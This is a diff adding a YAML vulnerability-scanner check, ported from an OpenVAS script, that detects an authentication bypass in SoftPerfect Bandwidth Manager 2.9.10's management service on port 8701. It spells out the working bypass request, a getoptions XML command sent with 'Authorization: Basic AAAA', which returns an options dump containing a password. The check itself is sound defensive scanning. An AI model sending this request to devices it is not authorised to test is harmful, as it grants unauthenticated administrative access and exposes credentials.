@@ -1,0 +1,88 @@
+# SoftPerfect Bandwidth Manager 2.9.10 — authentication bypass through a malformed Basic Authorization header
+#
+# The management service (default TCP 8701) of SoftPerfect Bandwidth Manager accepts any Authorization header
+# that is a Basic credential it cannot parse ("AAAA"), so the XML command interface answers without a login.
+#
+# Detection (read-only): a POST / without credentials must answer "Authorization header required" (the service
+# is the management interface and enforces authentication); the same POST of the getoptions command with
+# "Authorization: Basic AAAA" must then answer <status>OK</status> and carry a <password> element (the options
+# dump). The password value is only tested for presence, never copied into the finding. QoD 75.
+#
+# Source: Greenbone/OpenVAS NASL 2012/gb_softperfect_bandwidth_manager_54182.nasl
+# (OID 1.3.6.1.4.1.25623.1.0.103500, GPL-2.0-only). No CVE is assigned to this issue.
+uid: bfcf94d1-d323-4238-b979-9bda45735f36
+name: "SoftPerfect Bandwidth Manager authentication bypass"
+description: |
+  The management service of SoftPerfect Bandwidth Manager 2.9.10 treats a Basic Authorization header it cannot
+  decode as valid, so its XML command interface can be used without a login. The check first posts a request
+  without credentials and requires the "Authorization header required" reply, then posts the getoptions
+  command with "Authorization: Basic AAAA" and reports the bypass when the service answers
+  <status>OK</status> with an options dump that holds a password element. The password itself is only checked
+  for presence and is not reported. Nothing is changed on the device.
+cves: []
+severity: high
+category: auth-bypass
+confidence_base: 0.30
+tags: [softperfect, bandwidth-manager, auth-bypass, unauthenticated]
+services: [http, https]
+ports: [8701]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.securityfocus.com/bid/54182"
+  # Greenbone/OpenVAS NASL: 2012/gb_softperfect_bandwidth_manager_54182.nasl
+
+steps:
+  - id: init-noauth
+    action: set_var
+    var_name: noauth
+    var_value: {connected: false, banner: ""}
+
+  - id: init-bypass
+    action: set_var
+    var_name: bypass
+    var_value: {connected: false, banner: ""}
+
+  - id: init-gated
+    action: set_var
+    var_name: gated
+    var_value: "no"
+
+  - id: no-credentials
+    action: tcp_connect
+    port: "{{port}}"
+    send: "POST / HTTP/1.0\r\nContent-Type: text/xml\r\nContent-Length: 1\r\n\r\n"
+    timeout_secs: 10
+    store_as: noauth
+
+  - id: no-credentials-check
+    action: match
+    source: noauth.banner
+    pattern: "Authorization header required"
+    condition: "noauth.connected == true"
+    on_match:
+      set_vars:
+        gated: "yes"
+
+  - id: bypass-request
+    action: tcp_connect
+    port: "{{port}}"
+    send: "POST / HTTP/1.0\r\nContent-Type: text/xml\r\nContent-Length: 100\r\nAuthorization: Basic AAAA\r\n\r\n<?xml version=\"1.0\" encoding=\"windows-1252\"?>\n<request>\n    <command>getoptions</command>\n</request>"
+    timeout_secs: 10
+    condition: 'gated == "yes"'
+    store_as: bypass
+
+  - id: report
+    action: match
+    source: bypass.banner
+    pattern: "(?s)<status>OK</status>.*<password>[^<]+</password>"
+    condition: 'gated == "yes" && bypass.connected == true'
+    on_match:
+      finding:
+        title: "SoftPerfect Bandwidth Manager authentication bypass"
+        description: "The management service accepted the getoptions command with the undecodable header Authorization: Basic AAAA after refusing the same service without credentials, and returned its options including a password element. The device can be administered without a login."
+        remediation: "Update SoftPerfect Bandwidth Manager to a release that validates the Authorization header, and restrict the management port to trusted hosts."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "POST / with Authorization: Basic AAAA and the getoptions command returned <status>OK</status> and an options dump; the same service answered 'Authorization header required' without credentials"
+      stop: true
